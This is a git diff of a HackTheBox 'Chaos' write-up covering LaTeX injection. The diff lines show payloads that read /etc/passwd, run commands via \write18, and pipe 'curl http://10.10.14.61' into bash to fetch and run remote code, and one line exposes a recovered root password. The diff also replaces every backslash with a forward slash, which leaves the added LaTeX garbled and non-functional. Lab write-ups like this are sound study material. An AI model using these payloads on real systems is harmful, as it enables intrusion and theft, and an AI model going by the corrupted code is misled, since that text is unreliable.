@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Chaos HackTheBox Medium Linux machine writeup covering Password Guessing,
   abusing e-mail service (claws-mail), Crypto Challenge (Decrypt Secret Message
@@ -192,11 +192,11 @@ Message reveals a LaTeX service on `http://chaos.htb/J00_w1ll_f1Nd_n07H1n9_H3r3`
 >
 > P.S. – As you advised me, I encrypted the important message.
 >
-> [http://chaos.htb/J00\_w1ll\_f1Nd\_n07H1n9\_H3r3](http://chaos.htb/J00_w1ll_f1Nd_n07H1n9_H3r3)
+> [http://chaos.htb/J00/_w1ll/_f1Nd/_n07H1n9/_H3r3](http://chaos.htb/J00_w1ll_f1Nd_n07H1n9_H3r3)
 >
 > **Contrôles de blocage**
 >
-> Merci,\
+> Merci,/
 > **Ayush**
 >
 > Thanks, Ayush
@@ -222,8 +222,8 @@ We intercept the request
 We inject:
 
 ```latex
-\input{/etc/passwd}
-\include{password}
+/input{/etc/passwd}
+/include{password}
 ```
 
 <figure><img src="../../../.gitbook/assets/{7650F86A-4514-4582-B2BE-61E6B10C4C49}.png" alt=""><figcaption></figcaption></figure>
@@ -233,12 +233,12 @@ We inject:
 We execute a `id` command via:
 
 ```latex
-\immediate\write18{id > output}
-\newread\file
-\openin\file=output
-\read\file to\line
-\text{\line}
-\closein\file
+/immediate/write18{id > output}
+/newread/file
+/openin/file=output
+/read/file to/line
+/text{/line}
+/closein/file
 ```
 
 <figure><img src="../../../.gitbook/assets/{9AFA8CE4-D320-4F50-B4D1-22DC77AC3151}.png" alt=""><figcaption></figcaption></figure>
@@ -267,12 +267,12 @@ python3 -m http.server 80
 Injection du payload :
 
 ```latex
-\immediate\write18{curl http://10.10.14.61 | bash > output}
-\newread\file
-\openin\file=output
-\read\file to\line
-\text{\line}
-\closein\file
+/immediate/write18{curl http://10.10.14.61 | bash > output}
+/newread/file
+/openin/file=output
+/read/file to/line
+/text{/line}
+/closein/file
 ```
 
 <figure><img src="../../../.gitbook/assets/{E55FC9DB-C9E4-4D6E-9449-1FB79DC8AB03}.png" alt=""><figcaption></figcaption></figure>
@@ -343,7 +343,7 @@ We enter `jiujitsu` as the main password and recover:
 >
 > Website: https://chaos.htb:10000
 >
-> Username: 'root' Password: 'Thiv8wrej\~
+> Username: 'root' Password: 'Thiv8wrej/~
 
 Root connection:
 
